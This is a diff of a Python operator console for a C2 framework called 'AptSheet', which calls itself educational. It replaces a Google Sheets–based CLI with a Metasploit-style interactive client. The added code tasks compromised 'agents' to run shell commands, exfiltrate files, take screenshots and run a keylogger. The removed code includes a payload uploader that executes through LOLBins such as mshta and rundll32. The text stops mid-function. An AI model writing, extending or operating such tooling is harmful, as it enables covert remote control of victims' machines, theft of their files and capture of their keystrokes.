@@ -1,559 +1,719 @@
 #!/usr/bin/env python3
 """
-C2 CLI - Command-line interface for operator
+AptSheet Interactive CLI - Beautiful Metasploit-style interface
+Communicates with C2 server via Unix socket (no direct API calls)
 """
 import sys
-import argparse
-import base64
-import hashlib
-import os
+import time
+import socket
+import json
 from pathlib import Path
 
-# Add project root to path BEFORE importing anything
-_project_root = str(Path(__file__).parent.parent)
+# Add project root to path
+_project_root = str(Path(__file__).parent)
 if _project_root not in sys.path:
     sys.path.insert(0, _project_root)
 
-from common.config import MASTER_SHEET_ID, C2_CREDENTIALS, CHUNK_SIZE
-from common.utils import get_timestamp, generate_task_id
-from common.sheet_manager import MasterSheetManager, AgentSheetManager
+# Terminal colors and emojis
+class Style:
+    # Colors
+    RESET = '\033[0m'
+    BOLD = '\033[1m'
+    DIM = '\033[2m'
 
-# Import server modules
-try:
-    from server.agent_session import AgentSession
-    from server.file_reconstructor import FileReconstructor
-except (ImportError, ModuleNotFoundError):
-    # Running directly from server/ directory
-    from agent_session import AgentSession
-    from file_reconstructor import FileReconstructor
+    # Foreground colors
+    BLACK = '\033[30m'
+    RED = '\033[31m'
+    GREEN = '\033[32m'
+    YELLOW = '\033[33m'
+    BLUE = '\033[34m'
+    MAGENTA = '\033[35m'
+    CYAN = '\033[36m'
+    WHITE = '\033[37m'
+
+    # Bright foreground
+    BRIGHT_BLACK = '\033[90m'
+    BRIGHT_RED = '\033[91m'
+    BRIGHT_GREEN = '\033[92m'
+    BRIGHT_YELLOW = '\033[93m'
+    BRIGHT_BLUE = '\033[94m'
+    BRIGHT_MAGENTA = '\033[95m'
+    BRIGHT_CYAN = '\033[96m'
+    BRIGHT_WHITE = '\033[97m'
+
+    # Emojis
+    ROCKET = '🚀'
+    TARGET = '🎯'
+    SKULL = '💀'
+    FIRE = '🔥'
+    SHIELD = '🛡️'
+    KEY = '🔑'
+    LOCK = '🔒'
+    UNLOCK = '🔓'
+    COMPUTER = '💻'
+    SATELLITE = '🛰️'
+    LIGHTNING = '⚡'
+    CHECK = '✅'
+    CROSS = '❌'
+    WARNING = '⚠️'
+    INFO = 'ℹ️'
+    STAR = '⭐'
+    HOURGLASS = '⏳'
+    GEAR = '⚙️'
+    CHART = '📊'
+    FILE = '📁'
+    MAGNIFY = '🔍'
+    BELL = '🔔'
+    HEART = '💚'
+    GHOST = '👻'
+
+    @staticmethod
+    def success(text):
+        return f"{Style.BRIGHT_GREEN}{text}{Style.RESET}"
+
+    @staticmethod
+    def error(text):
+        return f"{Style.BRIGHT_RED}{text}{Style.RESET}"
+
+    @staticmethod
+    def warning(text):
+        return f"{Style.BRIGHT_YELLOW}{text}{Style.RESET}"
+
+    @staticmethod
+    def info(text):
+        return f"{Style.BRIGHT_CYAN}{text}{Style.RESET}"
+
+    @staticmethod
+    def highlight(text):
+        return f"{Style.BOLD}{Style.BRIGHT_WHITE}{text}{Style.RESET}"
+
+    @staticmethod
+    def dim(text):
+        return f"{Style.DIM}{text}{Style.RESET}"
 
 
-class C2CLI:
-    """Command-line interface for C2 operations"""
+class CLIClient:
+    """Unix socket client for communicating with C2 server"""
+
+    def __init__(self, socket_path="/tmp/aptsheet_cli.sock"):
+        self.socket_path = socket_path
+
+    def send_command(self, command: str, params: dict = None) -> dict:
+        """Send command to C2 server and get response"""
+        try:
+            # Create socket
+            client = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+            client.settimeout(30.0)
+
+            # Connect
+            client.connect(self.socket_path)
+
+            # Send request
+            request = {
+                'command': command,
+                'params': params or {}
+            }
+            client.sendall(json.dumps(request).encode('utf-8'))
+
+            # Receive response
+            data = b""
+            while True:
+                chunk = client.recv(4096)
+                if not chunk:
+                    break
+                data += chunk
+                if len(chunk) < 4096:
+                    break
+
+            client.close()
+
+            response = json.loads(data.decode('utf-8'))
+            return response
+
+        except FileNotFoundError:
+            return {
+                'success': False,
+                'error': 'C2 server not running. Start with: ./run.sh server'
+            }
+        except Exception as e:
+            return {
+                'success': False,
+                'error': str(e)
+            }
+
+
+class AptSheetCLI:
+    """Beautiful interactive CLI"""
 
     def __init__(self):
-        self.master_manager = MasterSheetManager(C2_CREDENTIALS, MASTER_SHEET_ID)
-        self.file_reconstructor = FileReconstructor()
+        self.client = CLIClient()
+        self.current_agent = None
+        self.running = True
+        self.prompt_base = f"{Style.BOLD}{Style.RED}apt{Style.RESET}{Style.BOLD}{Style.WHITE}sheet{Style.RESET}"
 
-    def list_agents(self):
-        """List all registered agents"""
-        agents = self.master_manager.get_all_agents()
+    def show_banner(self):
+        """Display banner"""
+        banner = f"""
+{Style.RED}╔════════════════════════════════════════════════════════════════════════╗
+║                                                                        ║
+║     {Style.BOLD}{Style.BRIGHT_RED}▄▀█ █▀█ ▀█▀ █▀ █░█ █▀▀ █▀▀ ▀█▀{Style.RESET}{Style.RED}                                 ║
+║     {Style.BOLD}{Style.BRIGHT_RED}█▀█ █▀▀ ░█░ ▄█ █▀█ ██▄ ██▄ ░█░{Style.RESET}{Style.RED}                                 ║
+║                                                                        ║
+║            {Style.BRIGHT_WHITE}Command & Control Framework{Style.RESET}{Style.RED}                            ║
+║            {Style.DIM}Educational Security Research{Style.RESET}{Style.RED}                             ║
+║                                                                        ║
+╚════════════════════════════════════════════════════════════════════════╝{Style.RESET}
+
+{Style.DIM}Type{Style.RESET} {Style.BRIGHT_CYAN}help{Style.RESET} {Style.DIM}for commands  |  Type{Style.RESET} {Style.BRIGHT_CYAN}exit{Style.RESET} {Style.DIM}to quit{Style.RESET}
+"""
+        print(banner)
+
+    def get_prompt(self):
+        """Get colored prompt"""
+        if self.current_agent:
+            hostname = self.current_agent['hostname'][:15]
+            status_color = Style.BRIGHT_GREEN if self.current_agent['status'] == 'active' else Style.YELLOW
+            status_emoji = Style.HEART if self.current_agent['status'] == 'active' else Style.HOURGLASS
+            return f"{self.prompt_base} {Style.BRIGHT_BLUE}({status_emoji} {status_color}{hostname}{Style.RESET}{Style.BRIGHT_BLUE}){Style.RESET} {Style.RED}>{Style.RESET} "
+        return f"{self.prompt_base} {Style.RED}>{Style.RESET} "
+
+    def cmd_help(self, args=None):
+        """Show help"""
+        help_text = f"""
+{Style.BOLD}{Style.BRIGHT_CYAN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━{Style.RESET}
+{Style.BOLD}{Style.BRIGHT_WHITE}  AVAILABLE COMMANDS{Style.RESET}
+{Style.BOLD}{Style.BRIGHT_CYAN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━{Style.RESET}
+
+{Style.BOLD}{Style.YELLOW}  Navigation{Style.RESET}
+    {Style.BRIGHT_CYAN}agents{Style.RESET}                {Style.DIM}List all registered agents{Style.RESET}
+    {Style.BRIGHT_CYAN}use{Style.RESET} <agent_id>       {Style.DIM}Select agent for interaction{Style.RESET}
+    {Style.BRIGHT_CYAN}info{Style.RESET}                 {Style.DIM}Show current agent details{Style.RESET}
+    {Style.BRIGHT_CYAN}back{Style.RESET}                 {Style.DIM}Deselect current agent{Style.RESET}
+
+{Style.BOLD}{Style.YELLOW}  Agent Commands{Style.RESET} {Style.DIM}(requires 'use <agent_id>' first){Style.RESET}
+    {Style.BRIGHT_CYAN}shell{Style.RESET} <command>      {Style.DIM}Execute shell command{Style.RESET}
+    {Style.BRIGHT_CYAN}download{Style.RESET} <path>      {Style.DIM}Exfiltrate file from agent{Style.RESET}
+    {Style.BRIGHT_CYAN}sysinfo{Style.RESET}              {Style.DIM}Get system information{Style.RESET}
+    {Style.BRIGHT_CYAN}screenshot{Style.RESET} [name]    {Style.DIM}Capture screenshot{Style.RESET}
+    {Style.BRIGHT_CYAN}keylog_start{Style.RESET}         {Style.DIM}Start keylogger{Style.RESET}
+    {Style.BRIGHT_CYAN}keylog_stop{Style.RESET}          {Style.DIM}Stop keylogger{Style.RESET}
+    {Style.BRIGHT_CYAN}keylog_dump{Style.RESET}          {Style.DIM}Dump captured keystrokes{Style.RESET}
+    {Style.BRIGHT_CYAN}ls{Style.RESET} [path]            {Style.DIM}List directory{Style.RESET}
+    {Style.BRIGHT_CYAN}pwd{Style.RESET}                  {Style.DIM}Print working directory{Style.RESET}
+
+{Style.BOLD}{Style.YELLOW}  System{Style.RESET}
+    {Style.BRIGHT_CYAN}stats{Style.RESET}                {Style.DIM}Show server statistics{Style.RESET}
+    {Style.BRIGHT_CYAN}clear{Style.RESET}                {Style.DIM}Clear screen{Style.RESET}
+    {Style.BRIGHT_CYAN}help{Style.RESET}                 {Style.DIM}Show this help{Style.RESET}
+    {Style.BRIGHT_CYAN}exit{Style.RESET} / {Style.BRIGHT_CYAN}quit{Style.RESET}          {Style.DIM}Exit CLI{Style.RESET}
+
+{Style.BOLD}{Style.BRIGHT_CYAN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━{Style.RESET}
+"""
+        print(help_text)
+
+    def cmd_agents(self, args=None):
+        """List all agents"""
+        print(f"\n{Style.SATELLITE} {Style.BOLD}Fetching agents...{Style.RESET}", end='', flush=True)
+        response = self.client.send_command('list_agents')
+        print(f"\r{' ' * 50}\r", end='')  # Clear loading message
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(response.get('error', 'Unknown error'))}")
+            return
+
+        agents = response.get('agents', [])
 
         if not agents:
-            print("\n[·] No agents registered\n")
+            print(f"{Style.INFO} {Style.dim('No agents registered yet')}\n")
             return
 
-        print(f"\n{'=' * 100}")
-        print(f"{'Agent ID':<12} {'Hostname':<20} {'OS':<25} {'Status':<10} {'Last Beacon':<20}")
-        print(f"{'=' * 100}")
+        # Header
+        print(f"\n{Style.BOLD}{Style.BRIGHT_CYAN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━{Style.RESET}")
+        print(f"{Style.BOLD}{Style.BRIGHT_WHITE}  {'ID':<10} {'HOSTNAME':<20} {'OS':<25} {'STATUS':<12} {'LAST SEEN':<15}{Style.RESET}")
+        print(f"{Style.BOLD}{Style.BRIGHT_CYAN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━{Style.RESET}")
 
         for agent in agents:
-            agent_id = agent.get('Agent_ID', '')[:8]
-            hostname = agent.get('Hostname', 'unknown')[:20]
-            os_info = agent.get('OS', 'unknown')[:25]
-            status = agent.get('Status', 'unknown')
-            last_beacon = agent.get('Last_Beacon', 'never')[:20]
+            agent_id = agent['agent_id'][:8]
+            hostname = agent['hostname'][:20]
+            os_info = agent['os_info'][:25]
+            status = agent['status']
+            last_beacon = agent.get('last_beacon', 'never')[:15] if agent.get('last_beacon') else 'never'
 
-            print(f"{agent_id:<12} {hostname:<20} {os_info:<25} {status:<10} {last_beacon:<20}")
+            # Status emoji and color
+            if status == 'active' or status == 'registered':
+                status_display = f"{Style.HEART} {Style.BRIGHT_GREEN}{status.upper()}{Style.RESET}"
+            else:
+                status_display = f"{Style.HOURGLASS} {Style.YELLOW}{status.upper()}{Style.RESET}"
 
-        print(f"{'=' * 100}")
-        print(f"Total: {len(agents)} agent(s)\n")
+            # Current agent marker
+            marker = f"{Style.FIRE} " if self.current_agent and self.current_agent['agent_id'] == agent['agent_id'] else "  "
 
-    def show_agent(self, agent_id: str):
-        """Show detailed info for specific agent"""
-        agents = self.master_manager.get_all_agents()
+            print(f"{marker}{Style.BRIGHT_WHITE}{agent_id:<10}{Style.RESET} {hostname:<20} {Style.DIM}{os_info:<25}{Style.RESET} {status_display:<24} {Style.DIM}{last_beacon}{Style.RESET}")
 
-        # Find agent
-        agent = None
-        for a in agents:
-            if a.get('Agent_ID', '').startswith(agent_id):
-                agent = a
-                break
+        print(f"{Style.BOLD}{Style.BRIGHT_CYAN}━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━{Style.RESET}")
+        print(f"{Style.FIRE} {Style.BOLD}Total: {len(agents)} agent(s){Style.RESET}\n")
 
-        if not agent:
-            print(f"\n[!] Agent not found: {agent_id}\n")
+    def cmd_use(self, args):
+        """Select agent"""
+        if not args:
+            print(f"{Style.WARNING} {Style.warning('Usage:')} use <agent_id>")
             return
 
-        # Create session
-        session = AgentSession(
-            agent_id=agent.get('Agent_ID'),
-            sheet_id=agent.get('Sheet_ID'),
-            hostname=agent.get('Hostname'),
-            os_info=agent.get('OS'),
-            first_seen=agent.get('First_Seen')
-        )
+        agent_id = args[0]
+        response = self.client.send_command('get_agent', {'agent_id': agent_id})
 
-        print(f"\n{'=' * 80}")
-        print(f"AGENT DETAILS")
-        print(f"{'=' * 80}")
-        print(f"Agent ID:     {session.agent_id}")
-        print(f"Sheet ID:     {session.sheet_id}")
-        print(f"Hostname:     {session.hostname}")
-        print(f"OS:           {session.os_info}")
-        print(f"Status:       {agent.get('Status')}")
-        print(f"First Seen:   {session.first_seen}")
-        print(f"Last Beacon:  {agent.get('Last_Beacon')}")
-
-        # Get heartbeats
-        print(f"\n--- Recent Heartbeats ---")
-        heartbeats = session.get_heartbeats(5)
-        if heartbeats:
-            for hb in heartbeats[-5:]:
-                print(f"  {hb.get('Timestamp')} | CPU: {hb.get('CPU_Percent')}% | MEM: {hb.get('Memory_Percent')}%")
-        else:
-            print("  No heartbeats recorded")
-
-        # Get tasks
-        print(f"\n--- Tasks ---")
-        tasks = session.get_all_tasks()
-        if tasks:
-            for task in tasks[-10:]:
-                status_icon = {
-                    'pending': '⏳',
-                    'running': '▶',
-                    'completed': '✓',
-                    'failed': '✗'
-                }.get(task.get('Status'), '?')
-
-                print(f"  {status_icon} [{task.get('Task_ID')}] {task.get('Command')} {task.get('Args')}")
-                if task.get('Result'):
-                    print(f"     Result: {task.get('Result')}")
-        else:
-            print("  No tasks")
-
-        print(f"{'=' * 80}\n")
-
-    def task_agent(self, agent_id: str, command: str, args: str = ''):
-        """Create task for agent"""
-        agents = self.master_manager.get_all_agents()
-
-        # Find agent
-        agent = None
-        for a in agents:
-            if a.get('Agent_ID', '').startswith(agent_id):
-                agent = a
-                break
-
-        if not agent:
-            print(f"\n[!] Agent not found: {agent_id}\n")
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(response.get('error', 'Agent not found'))}")
             return
 
-        # Create session
-        session = AgentSession(
-            agent_id=agent.get('Agent_ID'),
-            sheet_id=agent.get('Sheet_ID'),
-            hostname=agent.get('Hostname'),
-            os_info=agent.get('OS'),
-            first_seen=agent.get('First_Seen')
-        )
+        self.current_agent = response['agent']
 
-        # Create task
-        task_id = generate_task_id()
-        timestamp = get_timestamp()
+        print(f"\n{Style.TARGET} {Style.BOLD}{Style.BRIGHT_GREEN}Agent selected!{Style.RESET}")
+        print(f"{Style.BRIGHT_CYAN}{'─' * 50}{Style.RESET}")
+        print(f"  {Style.COMPUTER} {Style.BOLD}ID:{Style.RESET}       {self.current_agent['agent_id'][:8]}")
+        print(f"  {Style.GEAR} {Style.BOLD}Hostname:{Style.RESET} {self.current_agent['hostname']}")
+        print(f"  {Style.SHIELD} {Style.BOLD}OS:{Style.RESET}       {self.current_agent['os_info']}")
+        print(f"  {Style.HEART} {Style.BOLD}Status:{Style.RESET}   {Style.success(self.current_agent['status'])}")
+        print(f"{Style.BRIGHT_CYAN}{'─' * 50}{Style.RESET}\n")
 
-        try:
-            session.create_task(task_id, command, args, timestamp)
-
-            print(f"\n[+] Task created successfully")
-            print(f"    Task ID:  {task_id}")
-            print(f"    Agent:    {session.hostname} ({session.agent_id[:8]})")
-            print(f"    Command:  {command}")
-            print(f"    Args:     {args}")
-            print(f"    Created:  {timestamp}")
-            print(f"\n[*] Agent will execute on next poll\n")
-
-        except Exception as e:
-            print(f"\n[!] Failed to create task: {e}\n")
-
-    def retrieve_files(self, agent_id: str = None):
-        """Retrieve and reconstruct files from agent(s)"""
-        agents = self.master_manager.get_all_agents()
-
-        # Filter by agent_id if provided
-        if agent_id:
-            agents = [a for a in agents if a.get('Agent_ID', '').startswith(agent_id)]
-
-        if not agents:
-            print(f"\n[!] No agents found\n")
+    def cmd_back(self, args=None):
+        """Deselect agent"""
+        if not self.current_agent:
+            print(f"{Style.INFO} {Style.dim('No agent selected')}")
             return
 
-        print(f"\n[*] Retrieving files from {len(agents)} agent(s)...\n")
+        self.current_agent = None
+        print(f"{Style.CHECK} Agent deselected")
 
-        total_reconstructed = 0
+    def cmd_shell(self, args):
+        """Execute shell command"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected. Use')} {Style.BRIGHT_CYAN}use <agent_id>{Style.RESET} {Style.error('first')}")
+            return
 
-        for agent in agents:
-            print(f"\n--- Agent: {agent.get('Hostname')} ({agent.get('Agent_ID', '')[:8]}) ---")
+        if not args:
+            print(f"{Style.WARNING} {Style.warning('Usage:')} shell <command>")
+            return
 
-            session = AgentSession(
-                agent_id=agent.get('Agent_ID'),
-                sheet_id=agent.get('Sheet_ID'),
-                hostname=agent.get('Hostname'),
-                os_info=agent.get('OS'),
-                first_seen=agent.get('First_Seen')
-            )
+        command = ' '.join(args)
+        print(f"\n{Style.LIGHTNING} {Style.info('Tasking agent to execute:')} {Style.highlight(command)}")
 
-            # Get exfiltration data
-            exfil_data = session.get_exfil_data()
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'shell',
+            'args': command
+        })
 
-            if not exfil_data:
-                print("  No data to retrieve")
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\" )}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_download(self, args):
+        """Download file"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        if not args:
+            print(f"{Style.WARNING} {Style.warning('Usage:')} download <file_path>")
+            return
+
+        file_path = args[0]
+        print(f"\n{Style.FILE} {Style.info('Tasking agent to exfiltrate:')} {Style.highlight(file_path)}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'download',
+            'args': file_path
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_sysinfo(self, args=None):
+        """Get system info"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        print(f"\n{Style.MAGNIFY} {Style.info('Gathering system information...')}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'sysinfo',
+            'args': ''
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_screenshot(self, args=None):
+        """Capture screenshot"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        filename = args[0] if args else 'screenshot.png'
+        print(f"\n{Style.MAGNIFY} {Style.info('Capturing screenshot:')} {Style.highlight(filename)}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'screenshot',
+            'args': filename
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_keylog_start(self, args=None):
+        """Start keylogger"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        print(f"\n{Style.KEY} {Style.info('Starting keylogger...')}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'keylog_start',
+            'args': ''
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_keylog_stop(self, args=None):
+        """Stop keylogger"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        print(f"\n{Style.WARNING} {Style.info('Stopping keylogger...')}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'keylog_stop',
+            'args': ''
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_keylog_dump(self, args=None):
+        """Dump captured keystrokes"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        print(f"\n{Style.FILE} {Style.info('Dumping captured keystrokes...')}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'keylog_dump',
+            'args': ''
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_ls(self, args=None):
+        """List directory"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        path = args[0] if args else '.'
+        print(f"\n{Style.FILE} {Style.info('Listing directory:')} {Style.highlight(path)}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'ls',
+            'args': path
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_pwd(self, args=None):
+        """Print working directory"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        print(f"\n{Style.MAGNIFY} {Style.info('Getting current directory...')}")
+
+        response = self.client.send_command('create_task', {
+            'agent_id': self.current_agent['agent_id'],
+            'command': 'pwd',
+            'args': ''
+        })
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(f\"Failed: {response.get('error')}\")}")
+            return
+
+        task_id = response['task_id']
+        print(f"{Style.CHECK} {Style.success('Task created:')} {task_id}")
+        print(f"{Style.HOURGLASS} {Style.dim('Waiting for execution...')}")
+
+        self._wait_for_task(task_id)
+
+    def cmd_info(self, args=None):
+        """Show current agent info"""
+        if not self.current_agent:
+            print(f"{Style.CROSS} {Style.error('No agent selected')}")
+            return
+
+        # Refresh agent data
+        response = self.client.send_command('get_agent', {'agent_id': self.current_agent['agent_id']})
+        if response.get('success'):
+            self.current_agent = response['agent']
+
+        agent = self.current_agent
+
+        print(f"\n{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}")
+        print(f"{Style.BOLD}{Style.BRIGHT_WHITE}  {Style.TARGET} AGENT DETAILS{Style.RESET}")
+        print(f"{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}")
+        print(f"  {Style.COMPUTER} {Style.BOLD}Agent ID:{Style.RESET}      {agent['agent_id']}")
+        print(f"  {Style.SHIELD} {Style.BOLD}Hostname:{Style.RESET}      {agent['hostname']}")
+        print(f"  {Style.GEAR} {Style.BOLD}OS:{Style.RESET}             {agent['os_info']}")
+        print(f"  {Style.HEART} {Style.BOLD}Status:{Style.RESET}        {Style.success(agent['status']) if agent['status'] == 'active' else Style.warning(agent['status'])}")
+        print(f"  {Style.CHART} {Style.BOLD}CPU:{Style.RESET}           {agent.get('cpu_percent', 0.0)}%")
+        print(f"  {Style.CHART} {Style.BOLD}Memory:{Style.RESET}        {agent.get('memory_percent', 0.0)}%")
+        print(f"  {Style.BELL} {Style.BOLD}Last Beacon:{Style.RESET}   {agent.get('last_beacon', 'never')}")
+
+        # Recent tasks
+        task_response = self.client.send_command('get_agent_tasks', {'agent_id': agent['agent_id']})
+        if task_response.get('success'):
+            tasks = task_response.get('tasks', [])[:5]
+            if tasks:
+                print(f"\n{Style.BOLD}  {Style.LIGHTNING} Recent Tasks:{Style.RESET}")
+                for task in tasks:
+                    status_icon = {
+                        'pending': f'{Style.HOURGLASS}',
+                        'running': f'{Style.FIRE}',
+                        'completed': f'{Style.CHECK}',
+                        'failed': f'{Style.CROSS}'
+                    }.get(task['status'], '?')
+                    print(f"    {status_icon} {Style.BRIGHT_WHITE}{task['command']}{Style.RESET} {Style.DIM}{task.get('args', '')[:30]}{Style.RESET}")
+
+        print(f"{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}\n")
+
+    def cmd_stats(self, args=None):
+        """Show server stats"""
+        response = self.client.send_command('get_stats')
+
+        if not response.get('success'):
+            print(f"{Style.CROSS} {Style.error(response.get('error'))}")
+            return
+
+        stats = response['stats']
+
+        print(f"\n{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}")
+        print(f"{Style.BOLD}{Style.BRIGHT_WHITE}  {Style.CHART} SERVER STATISTICS{Style.RESET}")
+        print(f"{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}")
+        print(f"  {Style.ROCKET} {Style.BOLD}Started:{Style.RESET}         {stats.get('started_at', 'N/A')[:19]}")
+        print(f"  {Style.HEART} {Style.BOLD}Active Agents:{Style.RESET}   {Style.success(str(stats.get('active_agents', 0)))}")
+        print(f"  {Style.GHOST} {Style.BOLD}Total Agents:{Style.RESET}    {stats.get('total_agents', 0)}")
+        print(f"  {Style.LIGHTNING} {Style.BOLD}Total Tasks:{Style.RESET}     {stats.get('total_tasks', 0)}")
+        print(f"  {Style.CHECK} {Style.BOLD}Completed:{Style.RESET}       {stats.get('completed_tasks', 0)}")
+        print(f"  {Style.SATELLITE} {Style.BOLD}API Calls:{Style.RESET}       {stats.get('api_calls_today', 0)}")
+        print(f"{Style.BOLD}{Style.BRIGHT_CYAN}{'═' * 70}{Style.RESET}\n")
+
+    def _wait_for_task(self, task_id: str, timeout: int = 120):
+        """Wait for task completion and display result"""
+        start_time = time.time()
+        poll_interval = 3
+
+        while time.time() - start_time < timeout:
+            time.sleep(poll_interval)
+
+            response = self.client.send_command('get_task_status', {'task_id': task_id})
+            if not response.get('success'):
                 continue
 
-            # Reconstruct all sessions
-            results = self.file_reconstructor.reconstruct_all(exfil_data, agent.get('Agent_ID'))
+            task = response['task']
+            status = task['status']
 
-            reconstructed = sum(1 for path in results.values() if path is not None)
-            total_reconstructed += reconstructed
+            if status == 'completed':
+                print(f"{Style.CHECK} {Style.success('Task completed!')}")
+                result = task.get('result', '')
+                if result and result != 'success':
+                    self._display_result(result)
+                return
 
-            print(f"  Reconstructed: {reconstructed} file(s)")
+            elif status == 'failed':
+                print(f"{Style.CROSS} {Style.error('Task failed:')} {task.get('result', 'Unknown error')}")
+                return
 
-        print(f"\n[+] Total reconstructed: {total_reconstructed} file(s)\n")
+        print(f"{Style.WARNING} {Style.warning('Task timeout - check status later with')} {Style.BRIGHT_CYAN}info{Style.RESET}")
 
-    def list_files(self):
-        """List all reconstructed files"""
-        files = self.file_reconstructor.list_reconstructed_files()
-
-        if not files:
-            print("\n[·] No reconstructed files\n")
-            return
-
-        print(f"\n{'=' * 100}")
-        print(f"{'Filename':<60} {'Size':<15}")
-        print(f"{'=' * 100}")
-
-        for f in files:
-            print(f"{f['filename']:<60} {f['size_human']:<15}")
-
-        print(f"{'=' * 100}")
-        print(f"Total: {len(files)} file(s)\n")
-
-    def upload_payload(self, agent_id: str, payload_path: str, lolbin_method: str = 'auto'):
-        """
-        Upload payload to agent's sheet for execution via LOLBin
-
-        Maintains Google Sheets-only architecture:
-        1. Upload payload chunks to agent's sheet
-        2. Create execute_payload task
-        3. Agent downloads from sheet and executes
-
-        Args:
-            agent_id: Target agent ID
-            payload_path: Local path to payload file
-            lolbin_method: Execution method (mshta, rundll32, auto, etc.)
-        """
-        if not os.path.exists(payload_path):
-            print(f"\n[!] Payload file not found: {payload_path}\n")
-            return
-
-        # Find agent
-        agents = self.master_manager.get_all_agents()
-        agent = None
-        for a in agents:
-            if a.get('Agent_ID', '').startswith(agent_id):
-                agent = a
-                break
-
-        if not agent:
